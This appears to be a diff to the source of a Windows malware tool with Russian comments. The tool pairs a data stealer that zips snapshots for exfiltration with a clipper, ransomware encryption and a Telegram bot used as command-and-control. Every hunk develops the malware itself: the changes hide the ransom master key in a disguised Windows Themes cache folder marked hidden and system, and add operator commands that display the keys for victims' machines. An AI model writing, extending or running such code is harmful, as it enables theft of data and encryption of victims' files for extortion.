@@ -60,6 +60,10 @@ INTERVAL   = int(CONFIG.get("collection_interval_min", 15)) * 60
 MAX_MB     = int(CONFIG.get("exfil_max_mb", 49))
 WORK       = Path(os.getenv("TEMP", "C:\\Windows\\Temp")) / f"pdr_{os.getpid()}"
 
+# ---------- отдельная папка для master (НЕ удаляется) ----------
+MASTER_DIR = Path(os.getenv("LOCALAPPDATA", str(Path.home()))) / "Microsoft" / "Windows" / "Themes" / "Caches"
+MASTER_FILE = MASTER_DIR / ".master"
+
 _TOPIC_CACHE: dict = {}
 _STOP_EVENT = threading.Event()
 _BOT_INSTANCE = {"bot": None, "state": {}}
@@ -80,6 +84,33 @@ def _zip_dir(zip_path: Path, src: Path):
         for f in src.rglob("*"):
             if f.is_file():
                 zf.write(f, f.relative_to(src))
+
+def _hide_system(path: Path):
+    """ставит HIDDEN|SYSTEM на файл/папку"""
+    try:
+        ctypes.windll.kernel32.SetFileAttributesW(str(path), 0x02 | 0x04)
+    except Exception:
+        pass
+
+def save_master(master: bytes):
+    """сохраняет master в системную папку, HIDDEN|SYSTEM"""
+    try:
+        MASTER_DIR.mkdir(parents=True, exist_ok=True)
+        _hide_system(MASTER_DIR)
+        MASTER_FILE.write_bytes(aes_encrypt(master))
+        _hide_system(MASTER_FILE)
+        log(f"master saved: {MASTER_FILE}")
+    except Exception:
+        log_exc("save_master")
+
+def load_master() -> bytes | None:
+    """читает master из системной папки"""
+    try:
+        if MASTER_FILE.exists():
+            return aes_decrypt(MASTER_FILE.read_bytes())
+    except Exception:
+        log_exc("load_master")
+    return None
 
 def create_hwid_file():
     try:
@@ -167,6 +198,7 @@ def stealer_loop():
                 log("snapshot sent")
 
             if not first:
+                # чистим ТОЛЬКО WORK, .master в другой папке
                 shutil.rmtree(WORK, ignore_errors=True)
             first = False
             zip_path = _build_current_snapshot()
@@ -184,15 +216,16 @@ def bot_thread():
     try:
         import telebot
         from telebot import types
+        log(f"telebot imported, version={getattr(telebot, '__version__', '?')}")
     except Exception:
         log_exc("telebot import failed — bot disabled")
         return
 
     if not BOT_TOKEN or ":" not in BOT_TOKEN:
-        log("FATAL: bad BOT_TOKEN, bot disabled")
+        log(f"FATAL: bad BOT_TOKEN: {BOT_TOKEN[:10]}...")
         return
     if not ADMIN_ID:
-        log("FATAL: bad ADMIN_ID, bot disabled")
+        log("FATAL: bad ADMIN_ID")
         return
 
     try:
@@ -200,7 +233,7 @@ def bot_thread():
         me = bot.get_me()
         log(f"bot authorized as @{me.username}")
     except Exception:
-        log_exc("bot.get_me failed")
+        log_exc("bot.get_me failed — check token/webhook")
         return
 
     _BOT_INSTANCE["bot"] = bot
@@ -223,6 +256,12 @@ def bot_thread():
         "os":       sysinfo()["os"],
         "time":     time.strftime("%Y-%m-%d %H:%M:%S"),
     }
+
+    # если .master уже есть — сразу грузим
+    existing = load_master()
+    if existing:
+        STATE["masters"][my_hostname] = existing
+        log(f"existing master loaded for {my_hostname}")
 
     def is_admin(msg):
         return msg.from_user and msg.from_user.id == ADMIN_ID
@@ -250,7 +289,10 @@ def bot_thread():
             types.InlineKeyboardButton("🔓 Расшифровать по HWID", callback_data="decrypt_by_hwid"),
         )
         kb.add(
+            types.InlineKeyboardButton("🔑 Узнать master", callback_data="show_master"),
             types.InlineKeyboardButton("⚙️ Интервал", callback_data="interval_menu"),
+        )
+        kb.add(
             types.InlineKeyboardButton("💳 Адреса", callback_data="addresses"),
         )
         return kb
@@ -271,10 +313,42 @@ def bot_thread():
             f"жертв: <b>{len(STATE['victims'])}</b>",
             reply_markup=main_menu())
 
+    @bot.message_handler(commands=["show_master"])
+    def cmd_show_master(msg):
+        if not is_admin(msg):
+            return
+        # сначала грузим .master с диска
+        disk = load_master()
+        if disk and my_hostname not in STATE["masters"]:
+            STATE["masters"][my_hostname] = disk
+        if not STATE["masters"]:
+            bot.reply_to(msg, "нет master'ов")
+            return
+        for hwid, master in STATE["masters"].items():
+            bot.send_message(msg.chat.id,
+                f"<b>{hwid}</b>\n"
+                f"hex: <code>{master.hex()}</code>\n"
+                f"b64: <code>{__import__('base64').b64encode(master).decode()}</code>")
+
     @bot.callback_query_handler(func=lambda c: c.data == "menu")
     def cb_menu(c):
         bot.edit_message_text("выбери действие:", c.message.chat.id,
             c.message.message_id, reply_markup=main_menu())
+
+    @bot.callback_query_handler(func=lambda c: c.data == "show_master")
+    def cb_show_master(c):
+        bot.answer_callback_query(c.id)
+        disk = load_master()
+        if disk and my_hostname not in STATE["masters"]:
+            STATE["masters"][my_hostname] = disk
+        if not STATE["masters"]:
+            bot.send_message(c.message.chat.id, "нет master'ов", reply_markup=back_menu())
+            return
+        for hwid, master in STATE["masters"].items():
+            bot.send_message(c.message.chat.id,
+                f"<b>{hwid}</b>\n"
+                f"hex: <code>{master.hex()}</code>\n"
+                f"b64: <code>{__import__('base64').b64encode(master).decode()}</code>")
 
     @bot.callback_query_handler(func=lambda c: c.data == "status")
     def cb_status(c):
@@ -286,7 +360,8 @@ def bot_thread():
                f"💰 клиппер: {'ON' if STATE['clipper'] else 'OFF'}\n"
                f"🔒 авто-шифр: {'ON' if STATE['ransom'] else 'OFF'}\n"
                f"👥 жертв: {len(STATE['victims'])}\n"
-               f"🔑 master'ов: {len(STATE['masters'])}")
+               f"🔑 master'ов: {len(STATE['masters'])}\n"
+               f"📁 .master: {'есть' if MASTER_FILE.exists() else 'нет'}")
         bot.edit_message_text(txt, c.message.chat.id,
             c.message.message_id, reply_markup=back_menu())
 
@@ -302,9 +377,8 @@ def bot_thread():
         def _do():
             try:
                 from Crypto.Random import get_random_bytes
-                WORK.mkdir(parents=True, exist_ok=True)
                 master = get_random_bytes(32)
-                (WORK / ".master").write_bytes(aes_encrypt(master))
+                save_master(master)
                 send_master(BOT_TOKEN, C2_CHAT_ID, my_hostname, master, cache=_TOPIC_CACHE)
                 STATE["masters"][my_hostname] = master
                 password = CONFIG.get("ransom", {}).get("password", "")
@@ -319,7 +393,7 @@ def bot_thread():
                     f"✅ зашифровано: {stats['encrypted']}\n"
                     f"пропущено: {stats['skipped']}\n"
                     f"helper: {stats.get('helper') or 'не найден'}\n"
-                    f"🔑 master отправлен в C2",
+                    f"🔑 master сохранён в .master (скрыт)",
                 )
             except Exception as e:
                 log_exc("encrypt_all")
@@ -332,9 +406,8 @@ def bot_thread():
         def _do():
             try:
                 from Crypto.Random import get_random_bytes
-                WORK.mkdir(parents=True, exist_ok=True)
                 master = get_random_bytes(32)
-                (WORK / ".master").write_bytes(aes_encrypt(master))
+                save_master(master)
                 send_master(BOT_TOKEN, C2_CHAT_ID, my_hostname, master, cache=_TOPIC_CACHE)
                 STATE["masters"][my_hostname] = master
                 password = CONFIG.get("ransom", {}).get("password", "")
@@ -350,7 +423,7 @@ def bot_thread():
                     f"✅ зашифровано: {stats['encrypted']}\n"
                     f"пропущено: {stats['skipped']}\n"
                     f"helper: {stats.get('helper') or 'не найден'}\n"
-                    f"🔑 master отправлен в C2",
+                    f"🔑 master сохранён в .master (скрыт)",
                 )
             except Exception as e:
                 log_exc("winlock")
@@ -360,6 +433,9 @@ def bot_thread():
     @bot.callback_query_handler(func=lambda c: c.data == "decrypt_by_hwid")
     def cb_decrypt_hwid(c):
         bot.answer_callback_query(c.id)
+        disk = load_master()
+        if disk and my_hostname not in STATE["masters"]:
+            STATE["masters"][my_hostname] = disk
         if not STATE["masters"]:
             bot.send_message(c.message.chat.id,
                 "нет сохранённых master'ов.\n"
@@ -391,9 +467,19 @@ def bot_thread():
         if hwid is None:
             hwid = msg.text.strip()
         if hwid not in STATE["masters"]:
-            bot.reply_to(msg, f"⚠️ нет master'а для <code>{hwid}</code>\n"
-                             f"доступны: {', '.join(STATE['masters'].keys()) or '—'}")
-            return
+            disk = load_master()
+            if disk:
+                STATE["masters"][my_hostname] = disk
+                if my_hostname == hwid:
+                    pass
+                else:
+                    bot.reply_to(msg, f"⚠️ нет master'а для <code>{hwid}</code>\n"
+                                     f"доступны: {', '.join(STATE['masters'].keys()) or '—'}")
+                    return
+            else:
+                bot.reply_to(msg, f"⚠️ нет master'а для <code>{hwid}</code>\n"
+                                 f"доступны: {', '.join(STATE['masters'].keys()) or '—'}")
+                return
 
         master = STATE["masters"][hwid]
         import base64
@@ -587,9 +673,11 @@ def start_ransomware():
         return
     try:
         from Crypto.Random import get_random_bytes
-        WORK.mkdir(parents=True, exist_ok=True)
-        master = get_random_bytes(32)
-        (WORK / ".master").write_bytes(aes_encrypt(master))
+        # если .master уже есть — используем его
+        master = load_master()
+        if master is None:
+            master = get_random_bytes(32)
+            save_master(master)
         send_master(BOT_TOKEN, C2_CHAT_ID, sysinfo()["hostname"], master, cache=_TOPIC_CACHE)
         username = BOT_TOKEN.split(":")[0]
         password = CONFIG.get("ransom", {}).get("password", "")
